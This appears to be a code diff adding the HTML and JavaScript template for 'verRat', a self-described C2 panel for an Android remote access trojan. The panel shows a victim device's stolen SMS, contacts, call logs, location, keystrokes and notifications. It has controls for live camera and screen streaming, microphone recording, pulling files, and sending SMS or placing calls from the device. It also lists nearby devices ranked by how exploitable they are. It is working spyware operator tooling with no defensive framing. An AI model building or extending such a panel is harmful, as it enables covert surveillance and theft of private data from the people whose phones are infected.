@@ -1,0 +1,352 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>verRat — {{ device.name or device.id }}</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  :root{--bg:#0d0f14;--surface:#161b25;--border:#1e2733;--accent:#4fc3f7;--text:#e0e0e0;--muted:#546e7a;--green:#66bb6a;--red:#ef5350;--orange:#ffa726}
+  body{background:var(--bg);color:var(--text);font-family:'Segoe UI',sans-serif;display:flex;height:100vh;overflow:hidden}
+  .sidebar{width:220px;background:var(--surface);border-right:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0}
+  .sidebar .brand{padding:24px 20px;border-bottom:1px solid var(--border)}
+  .sidebar .brand span{font-size:20px;font-weight:700;color:var(--accent);letter-spacing:2px}
+  .sidebar .brand sub{font-size:10px;color:var(--muted);letter-spacing:3px;display:block}
+  .sidebar nav a{display:flex;align-items:center;gap:10px;padding:11px 20px;color:var(--muted);text-decoration:none;font-size:13px;transition:all .2s}
+  .sidebar nav a:hover{color:var(--accent);background:#1a2233}
+  .sidebar nav a.active{color:var(--accent);background:#1a2233}
+  .sidebar .logout{padding:16px 20px;border-top:1px solid var(--border)}
+  .sidebar .logout a{color:var(--muted);font-size:12px;text-decoration:none}
+  /* tabs layout */
+  .main{flex:1;display:flex;flex-direction:column;overflow:hidden}
+  .topbar{padding:14px 24px;border-bottom:1px solid var(--border);background:var(--surface);display:flex;align-items:center;justify-content:space-between}
+  .topbar h1{font-size:14px;font-weight:600}
+  .topbar .back{color:var(--muted);font-size:12px;text-decoration:none;margin-right:12px}
+  .topbar .back:hover{color:var(--accent)}
+  .status-pill{display:inline-block;padding:3px 10px;border-radius:12px;font-size:11px;font-weight:700}
+  .status-pill.online{background:#0d2a1a;color:var(--green);border:1px solid #1b4a2a}
+  .status-pill.offline{background:#1a0a0a;color:#666;border:1px solid #2a1a1a}
+  .tabs-bar{display:flex;border-bottom:1px solid var(--border);background:var(--surface);padding:0 24px}
+  .tab-btn{background:none;border:none;color:var(--muted);padding:12px 16px;font-size:12px;cursor:pointer;border-bottom:2px solid transparent;letter-spacing:.5px;transition:all .2s}
+  .tab-btn:hover{color:var(--text)}
+  .tab-btn.active{color:var(--accent);border-bottom-color:var(--accent)}
+  .tab-content{flex:1;overflow-y:auto;padding:24px;display:none}
+  .tab-content.active{display:block}
+  /* info grid */
+  .info-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:16px;margin-bottom:24px}
+  .info-card{background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:18px 22px}
+  .info-card .k{font-size:11px;color:var(--muted);letter-spacing:1px;text-transform:uppercase;margin-bottom:6px}
+  .info-card .v{font-size:15px;font-weight:600}
+  /* cmd panel */
+  .cmd-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:24px}
+  .cmd-btn{background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:14px;cursor:pointer;color:var(--text);font-size:12px;text-align:center;transition:all .2s;display:flex;flex-direction:column;align-items:center;gap:8px}
+  .cmd-btn:hover{border-color:var(--accent);color:var(--accent);background:#1a2233}
+  .cmd-btn svg{width:20px;height:20px}
+  /* table */
+  .tbl-card{background:var(--surface);border:1px solid var(--border);border-radius:10px;overflow:hidden;margin-bottom:16px}
+  .tbl-card .hdr{padding:12px 20px;border-bottom:1px solid var(--border);font-size:12px;font-weight:600;color:var(--accent)}
+  table{width:100%;border-collapse:collapse}
+  th{text-align:left;padding:10px 20px;font-size:11px;color:var(--muted);letter-spacing:1px;text-transform:uppercase;border-bottom:1px solid var(--border)}
+  td{padding:11px 20px;font-size:12px;border-bottom:1px solid #111622}
+  tr:last-child td{border-bottom:none}
+  tr:hover td{background:#1a2233}
+  /* camera */
+  #cameraFeed{width:100%;border-radius:8px;background:#000;min-height:280px;object-fit:contain;border:1px solid var(--border)}
+  .stream-controls{display:flex;gap:10px;margin-top:12px}
+  .btn{background:var(--accent);color:#0d0f14;border:none;border-radius:6px;padding:8px 18px;font-size:12px;font-weight:700;cursor:pointer}
+  .btn.red{background:var(--red);color:#fff}
+  .btn.orange{background:var(--orange);color:#0d0f14}
+  /* map placeholder */
+  #mapBox{width:100%;height:300px;background:#111622;border:1px solid var(--border);border-radius:8px;display:flex;align-items:center;justify-content:center;color:var(--muted);font-size:13px}
+  /* nearby */
+  .exploit-easy{color:var(--red);font-weight:700}
+  .exploit-med{color:var(--orange)}
+  .exploit-hard{color:var(--muted)}
+  .rooted-badge{background:#1a1200;color:var(--orange);border:1px solid #2a2000;border-radius:4px;padding:2px 7px;font-size:10px;font-weight:700}
+  /* file manager */
+  .file-input{background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:8px 12px;color:var(--text);font-size:12px;outline:none;width:280px}
+  .console-box{background:#070a0f;border:1px solid var(--border);border-radius:8px;padding:14px;font-family:'Cascadia Code','Consolas',monospace;font-size:12px;color:#a0cfaa;min-height:120px;white-space:pre-wrap;margin-bottom:12px}
+</style>
+</head>
+<body>
+<aside class="sidebar">
+  <div class="brand"><span>verRat</span><sub>C2 PANEL</sub></div>
+  <nav>
+    <a href="/">&#8592; All Devices</a>
+    <a href="#" class="active">{{ device.name or 'Device' }}</a>
+  </nav>
+  <div class="logout"><a href="/logout">→ Logout</a></div>
+</aside>
+<div class="main">
+  <div class="topbar">
+    <div>
+      <span style="color:var(--muted);font-size:12px">{{ device.model or '' }} · Android {{ device.android_version or '?' }}</span>
+      <h1 style="margin-top:3px">{{ device.name or device.id }}</h1>
+    </div>
+    <div style="display:flex;align-items:center;gap:12px">
+      <span class="status-pill {% if is_online %}online{% else %}offline{% endif %}">{% if is_online %}● Online{% else %}○ Offline{% endif %}</span>
+      <span style="color:var(--muted);font-size:12px">IP: <b style="color:var(--text)">{{ device.ip }}</b></span>
+      <span style="color:var(--muted);font-size:12px">🔋 {{ device.battery }}%</span>
+      {% if device.is_rooted %}<span style="background:#1a1200;color:var(--orange);border:1px solid #2a2000;border-radius:5px;padding:3px 9px;font-size:11px;font-weight:700">⚡ ROOTED</span>{% endif %}
+    </div>
+  </div>
+  <div class="tabs-bar">
+    <button class="tab-btn active" onclick="showTab('overview',this)">Overview</button>
+    <button class="tab-btn" onclick="showTab('camera',this)">Camera</button>
+    <button class="tab-btn" onclick="showTab('screen',this)">Screen</button>
+    <button class="tab-btn" onclick="showTab('sms',this)">SMS ({{ sms|length }})</button>
+    <button class="tab-btn" onclick="showTab('contacts',this)">Contacts ({{ contacts|length }})</button>
+    <button class="tab-btn" onclick="showTab('calls',this)">Calls ({{ calls|length }})</button>
+    <button class="tab-btn" onclick="showTab('location',this)">Location</button>
+    <button class="tab-btn" onclick="showTab('nearby',this)">Nearby ({{ nearby|length }})</button>
+    <button class="tab-btn" onclick="showTab('files',this)">Files</button>
+    <button class="tab-btn" onclick="showTab('keylog',this)">Keylog ({{ keylogs|length }})</button>
+    <button class="tab-btn" onclick="showTab('notif',this)">Notifications</button>
+  </div>
+
+  <!-- OVERVIEW -->
+  <div id="tab-overview" class="tab-content active">
+    <div class="info-grid">
+      <div class="info-card"><div class="k">Device ID</div><div class="v" style="font-size:11px;font-family:monospace">{{ device.id }}</div></div>
+      <div class="info-card"><div class="k">First Seen</div><div class="v" style="font-size:13px">{{ device.first_seen[:19] if device.first_seen else 'N/A' }}</div></div>
+      <div class="info-card"><div class="k">Last Seen</div><div class="v" style="font-size:13px">{{ device.last_seen[:19] if device.last_seen else 'N/A' }}</div></div>
+    </div>
+    <div class="cmd-grid">
+      <button class="cmd-btn" onclick="cmd('get_sms')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>Get SMS
+      </button>
+      <button class="cmd-btn" onclick="cmd('get_contacts')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>Get Contacts
+      </button>
+      <button class="cmd-btn" onclick="cmd('get_calls')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 12 19.79 19.79 0 0 1 1.61 3.37 2 2 0 0 1 3.59 1h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 8.56a16 16 0 0 0 6.29 6.29l1.62-1.37a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"/></svg>Call Logs
+      </button>
+      <button class="cmd-btn" onclick="cmd('get_location')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="3"/><path d="M12 2a7 7 0 0 1 7 7c0 5.25-7 13-7 13S5 14.25 5 9a7 7 0 0 1 7-7z"/></svg>Get Location
+      </button>
+      <button class="cmd-btn" onclick="cmd('scan_nearby')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="2"/><path d="M16.24 7.76a6 6 0 0 1 0 8.49m-8.48-.01a6 6 0 0 1 0-8.49m11.31-2.82a10 10 0 0 1 0 14.14m-14.14 0a10 10 0 0 1 0-14.14"/></svg>Scan Nearby
+      </button>
+      <button class="cmd-btn" onclick="cmd('list_files',{path:'/sdcard'})">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>File Manager
+      </button>
+      <button class="cmd-btn" onclick="cmd('camera',{facing:'front'})">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/></svg>Capture Photo
+      </button>
+      <button class="cmd-btn" onclick="cmd('record_mic',{duration:10})">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/><line x1="12" y1="19" x2="12" y2="23"/><line x1="8" y1="23" x2="16" y2="23"/></svg>Record Mic
+      </button>
+      <button class="cmd-btn" onclick="cmd('get_apps')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="7" width="20" height="14" rx="2"/><path d="M16 21V5a2 2 0 0 0-2-2h-4a2 2 0 0 0-2 2v16"/></svg>App List
+      </button>
+      <button class="cmd-btn" onclick="cmd('send_sms',{number:prompt('Number:'),text:prompt('Text:')})"
+        style="border-color:#ef5350;color:#ef5350">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>Send SMS
+      </button>
+      <button class="cmd-btn" onclick="cmd('call',{number:prompt('Number to call:')})"
+        style="border-color:#ef5350;color:#ef5350">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 12 19.79 19.79 0 0 1 1.61 3.37 2 2 0 0 1 3.59 1h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 8.56a16 16 0 0 0 6.29 6.29l1.62-1.37a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"/></svg>Make Call
+      </button>
+      <button class="cmd-btn" onclick="cmd('vibrate')">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="7" y="2" width="10" height="20" rx="2"/></svg>Vibrate
+      </button>
+    </div>
+    <div class="console-box" id="cmdLog">Ready. Select a command above.
+</div>
+  </div>
+
+  <!-- CAMERA -->
+  <div id="tab-camera" class="tab-content">
+    <img id="cameraFeed" src="" alt="Waiting for frame...">
+    <div class="stream-controls">
+      <button class="btn" onclick="startStream('camera','front')">Front Camera</button>
+      <button class="btn" onclick="startStream('camera','back')">Back Camera</button>
+      <button class="btn red" onclick="stopStream()">Stop</button>
+    </div>
+  </div>
+
+  <!-- SCREEN -->
+  <div id="tab-screen" class="tab-content">
+    <img id="screenFeed" src="" style="width:100%;border-radius:8px;background:#000;min-height:280px;border:1px solid var(--border)" alt="Waiting...">
+    <div class="stream-controls">
+      <button class="btn" onclick="startStream('screen')">Start Screen Stream</button>
+      <button class="btn red" onclick="stopStream()">Stop</button>
+    </div>
+  </div>
+
+  <!-- SMS -->
+  <div id="tab-sms" class="tab-content">
+    <div class="tbl-card"><div class="hdr">SMS Messages</div>
+    <table><thead><tr><th>From/To</th><th>Message</th><th>Type</th><th>Date</th></tr></thead><tbody>
+    {% for s in sms %}
+    <tr><td style="font-weight:600">{{ s.address }}</td><td>{{ s.body[:120] }}</td>
+        <td>{{ s.type }}</td><td style="color:var(--muted);font-size:11px">{{ s.date }}</td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- CONTACTS -->
+  <div id="tab-contacts" class="tab-content">
+    <div class="tbl-card"><div class="hdr">Contacts</div>
+    <table><thead><tr><th>Name</th><th>Phone</th><th>Email</th></tr></thead><tbody>
+    {% for c in contacts %}
+    <tr><td>{{ c.name }}</td><td style="font-family:monospace">{{ c.phone }}</td><td style="color:var(--muted)">{{ c.email }}</td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- CALLS -->
+  <div id="tab-calls" class="tab-content">
+    <div class="tbl-card"><div class="hdr">Call Logs</div>
+    <table><thead><tr><th>Number</th><th>Name</th><th>Type</th><th>Duration</th><th>Date</th></tr></thead><tbody>
+    {% for c in calls %}
+    <tr><td style="font-family:monospace">{{ c.number }}</td><td>{{ c.name }}</td>
+        <td>{{ c.type }}</td><td>{{ c.duration }}s</td>
+        <td style="color:var(--muted);font-size:11px">{{ c.date }}</td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- LOCATION -->
+  <div id="tab-location" class="tab-content">
+    <div class="info-grid" style="margin-bottom:16px">
+      <div class="info-card"><div class="k">Latitude</div><div class="v">{{ location.lat if location else 'N/A' }}</div></div>
+      <div class="info-card"><div class="k">Longitude</div><div class="v">{{ location.lng if location else 'N/A' }}</div></div>
+      <div class="info-card"><div class="k">Accuracy</div><div class="v">{{ location.accuracy if location else 'N/A' }}m</div></div>
+    </div>
+    {% if location %}
+    <div id="mapBox">
+      <a href="https://maps.google.com/?q={{ location.lat }},{{ location.lng }}" target="_blank"
+         style="color:var(--accent);text-decoration:none;font-size:13px">
+        🗺️ Open in Google Maps &rarr;
+      </a>
+    </div>
+    {% else %}
+    <div id="mapBox">No location data. Click “Get Location” in Overview.</div>
+    {% endif %}
+  </div>
+
+  <!-- NEARBY -->
+  <div id="tab-nearby" class="tab-content">
+    <div class="tbl-card"><div class="hdr">Nearby Devices (Bluetooth + Wi-Fi)</div>
+    <table><thead><tr><th>Type</th><th>Name</th><th>MAC / BSSID</th><th>RSSI</th><th>Root</th><th>Exploitability</th><th>Time</th></tr></thead><tbody>
+    {% for d in nearby %}
+    <tr>
+      <td>{{ d.type }}</td>
+      <td>{{ d.name or '(hidden)' }}</td>
+      <td style="font-family:monospace;font-size:11px">{{ d.address }}</td>
+      <td>{{ d.rssi }} dBm</td>
+      <td>{% if d.is_rooted %}<span class="rooted-badge">⚡ Root</span>{% else %}—{% endif %}</td>
+      <td class="{% if d.exploitable == 'easy' %}exploit-easy{% elif d.exploitable == 'medium' %}exploit-med{% else %}exploit-hard{% endif %}">
+        {{ d.exploitable or 'unknown' }}
+      </td>
+      <td style="color:var(--muted);font-size:11px">{{ d.timestamp[:19] if d.timestamp else '' }}</td>
+    </tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- FILES -->
+  <div id="tab-files" class="tab-content">
+    <div style="display:flex;gap:10px;margin-bottom:16px;align-items:center">
+      <input class="file-input" id="filePath" value="/sdcard" placeholder="Remote path...">
+      <button class="btn" onclick="cmd('list_files',{path:document.getElementById('filePath').value})">List</button>
+      <button class="btn" onclick="cmd('pull_file',{path:document.getElementById('filePath').value})">Pull File</button>
+    </div>
+    <div class="console-box" id="fileLog">File manager output appears here.
+</div>
+    <div class="tbl-card" style="margin-top:16px"><div class="hdr">Received Files</div>
+    <table><thead><tr><th>Name</th><th>Size</th><th>Type</th><th>Received</th><th></th></tr></thead><tbody>
+    {% for f in files %}
+    <tr><td>{{ f.filename }}</td><td>{{ f.size }} B</td><td style="color:var(--muted)">{{ f.mime }}</td>
+        <td style="color:var(--muted);font-size:11px">{{ f.created_at[:19] if f.created_at else '' }}</td>
+        <td><a href="/download/{{ f.id }}" class="btn" style="font-size:11px;padding:4px 10px">Download</a></td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- KEYLOG -->
+  <div id="tab-keylog" class="tab-content">
+    <div class="tbl-card"><div class="hdr">Keylogger</div>
+    <table><thead><tr><th>App</th><th>Text</th><th>Time</th></tr></thead><tbody>
+    {% for k in keylogs %}
+    <tr><td style="color:var(--accent)">{{ k.app }}</td><td>{{ k.text }}</td>
+        <td style="color:var(--muted);font-size:11px">{{ k.timestamp[:19] if k.timestamp else '' }}</td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+
+  <!-- NOTIFICATIONS -->
+  <div id="tab-notif" class="tab-content">
+    <div class="tbl-card"><div class="hdr">Notifications</div>
+    <table><thead><tr><th>App</th><th>Title</th><th>Body</th><th>Time</th></tr></thead><tbody>
+    {% for n in notifications %}
+    <tr><td style="color:var(--accent)">{{ n.app }}</td><td>{{ n.title }}</td>
+        <td style="color:var(--muted)">{{ n.body }}</td>
+        <td style="color:var(--muted);font-size:11px">{{ n.timestamp[:19] if n.timestamp else '' }}</td></tr>
+    {% endfor %}
+    </tbody></table></div>
+  </div>
+</div>
+
+<script src="https://cdn.socket.io/4.7.4/socket.io.min.js"></script>
+<script>
+const DEVICE_ID = '{{ device.id }}';
+const socket   = io('/panel');
+let streamInterval = null;
+
+function showTab(name, btn) {
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+  document.getElementById('tab-' + name).classList.add('active');
+  btn.classList.add('active');
+}
+
+function cmd(c, args) {
+  if (!args) args = {};
+  fetch('/api/send_command', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({device_id: DEVICE_ID, command: c, args: args})
+  }).then(r => r.json()).then(d => {
+    log('CMD: ' + c + ' → ' + d.status);
+  });
+}
+
+function log(msg) {
+  const el = document.getElementById('cmdLog');
+  el.textContent += '\n' + new Date().toLocaleTimeString() + ' ' + msg;
+  el.scrollTop = el.scrollHeight;
+}
+
+function startStream(type, facing) {
+  cmd(type === 'camera' ? 'start_camera_stream' : 'start_screen_stream',
+      facing ? {facing} : {});
+  log('Stream started: ' + type);
+}
+
+function stopStream() {
+  cmd('stop_stream');
+  log('Stream stopped.');
+}
+
+socket.on('camera_frame', function(data) {
+  if (data.device_id !== DEVICE_ID) return;
+  document.getElementById('cameraFeed').src = 'data:image/jpeg;base64,' + data.frame;
+});
+
+socket.on('screen_frame', function(data) {
+  if (data.device_id !== DEVICE_ID) return;
+  document.getElementById('screenFeed').src = 'data:image/jpeg;base64,' + data.frame;
+});
+
+socket.on('live_data', function(data) {
+  if (data.device_id !== DEVICE_ID) return;
+  log('Live data received: ' + data.type);
+  if (data.type === 'file') {
+    document.getElementById('fileLog').textContent += '\nFile received: ' + data.data.name;
+  }
+});
+</script>
+</body>
+</html>
